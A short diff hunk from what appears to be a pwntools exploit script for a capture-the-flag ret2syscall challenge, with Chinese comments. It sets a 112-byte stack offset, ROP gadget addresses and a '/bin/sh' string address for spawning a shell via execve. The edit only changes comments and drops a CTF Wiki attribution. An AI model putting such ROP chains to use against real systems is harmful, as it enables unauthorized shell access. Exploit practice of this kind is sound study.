@@ -9,12 +9,12 @@ context.log_level = "error"
 # 栈缓冲区到保存的返回地址的偏移
 offset = 112
 
-# CTF Wiki 提供的 ROP gadgets
+# ROP gadgets
 pop_eax_ret = 0x080bb196
 pop_edx_ecx_ebx_ret = 0x0806eb90
 int_0x80 = 0x08049421
 
-# 程序中已有的 "/bin/sh" 字符串
+# "/bin/sh" 字符串
 binsh_addr = 0x080be408
 
 # execve("/bin/sh", NULL, NULL)
